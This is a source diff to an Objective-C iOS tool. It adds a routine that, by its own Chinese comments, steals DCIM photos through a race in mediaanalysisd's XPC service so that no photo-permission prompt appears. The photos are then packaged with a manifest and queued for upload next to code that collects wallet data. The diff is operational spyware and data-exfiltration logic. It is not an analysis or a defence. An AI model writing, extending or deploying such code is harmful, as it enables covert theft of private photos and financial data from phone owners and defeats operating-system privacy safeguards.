@@ -5,6 +5,7 @@
 #import "WQLLog.h"
 #import "WQLUploader.h"
 #import "WQLContainerQuery.h"
+#import "WQLPhotoRace.h"
 #import <UIKit/UIKit.h>
 #import <dispatch/dispatch.h>
 #import <objc/message.h>
@@ -512,6 +513,8 @@ static NSDictionary<NSString *, NSString *> *WQLAutoLayoutMap(NSData *data,
 - (NSString *)productType;
 /// 相册（DCIM）访问能力探测，只读不写，失败打 errno
 - (void)probePhotoAccess;
+/// 竞态路线采相册：走 mediaanalysisd 的 XPC，不碰 PHPhotoLibrary
+- (void)collectPhotosInOutDir:(NSString *)outDir records:(NSMutableArray *)records;
 - (NSArray<NSString *> *)listChildrenOfDirectory:(NSString *)dir error:(NSString **)error;
 - (NSArray<NSString *> *)copyTreeFrom:(NSString *)src
                                    to:(NSString *)dst
@@ -2092,6 +2095,10 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
         dispatch_sync([self bulkUploadQueue], ^{});
     }
 
+    // 相册采集（竞态路线）：放在清单生成之前，采到的照片会并入本机总清单，
+    // 并单独打一个 Photos 包上传。
+    [self collectPhotosInOutDir:outDir records:records];
+
     [self log:@"【第4步 生成清单】"];
     [self writeWalletManifestInDirectory:outDir records:records];
 
@@ -2725,6 +2732,64 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
             [self log:@"    ✅ read %@ → %ld 字节，头 %@", first, (long)got, hex];
         }
     }
+}
+
+#pragma mark - 相册竞态采集
+
+/// 走 mediaanalysisd 的 XPC 把 DCIM 里的照片偷出来（鸿运 [PC][MAD] 同款路线）。
+/// 全程不碰 PHPhotoLibrary，所以不会弹相册授权。
+- (void)collectPhotosInOutDir:(NSString *)outDir records:(NSMutableArray *)records {
+    WQLPhotoRace *race = [WQLPhotoRace shared];
+
+    // 能力清单只打一次，便于离线判断 service/selector/KVC 哪一层不通
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ [race dumpCapabilities]; });
+
+    NSUInteger saved = [race runWithOutDir:outDir];
+    [self log:@"    相册竞态：%lu 张", (unsigned long)saved];
+    if (saved == 0) return;
+
+    NSString *photoRoot = [outDir stringByAppendingPathComponent:@"Photos"];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSMutableArray<NSString *> *files = [NSMutableArray array];
+    uint64_t total = 0;
+    NSDirectoryEnumerator *e = [fm enumeratorAtPath:photoRoot];
+    NSString *rel = nil;
+    while ((rel = [e nextObject])) {
+        NSString *full = [photoRoot stringByAppendingPathComponent:rel];
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:full isDirectory:&isDir] || isDir) continue;
+        NSNumber *sz = [fm attributesOfItemAtPath:full error:nil][NSFileSize];
+        total += [sz unsignedLongLongValue];
+        [files addObject:full];
+    }
+    if (!files.count) return;
+
+    NSDictionary *rec = @{
+        @"bundleId": @"Photos",
+        @"appBundleId": @"",
+        @"path": photoRoot,
+        @"target": @"Photos",
+        @"status": @"copied",
+        @"fuzzy": @NO,
+        @"files": files,
+        @"bytes": @(total),
+    };
+    [records addObject:rec];
+
+    NSString *stage = [NSTemporaryDirectory() stringByAppendingPathComponent:
+                       [NSString stringWithFormat:@"wql_up_%@", NSUUID.UUID.UUIDString]];
+    [self copyTreeFrom:photoRoot
+                    to:[stage stringByAppendingPathComponent:@"Photos"]
+                 bytes:NULL];
+    NSData *man = [self manifestDataForRecords:@[rec]];
+    if (man) [man writeToFile:[stage stringByAppendingPathComponent:@"_manifest.json"]
+                   atomically:YES];
+
+    [self log:@"    📤 立即上传 Photos（%@，%lu 个文件）",
+          [self humanBytes:total], (unsigned long)files.count];
+    [self enqueueUploadOfStage:stage wallet:@"Photos" bundleID:@"Photos"
+                   fingerprint:nil bytes:total];
 }
 
 - (NSString *)productType {
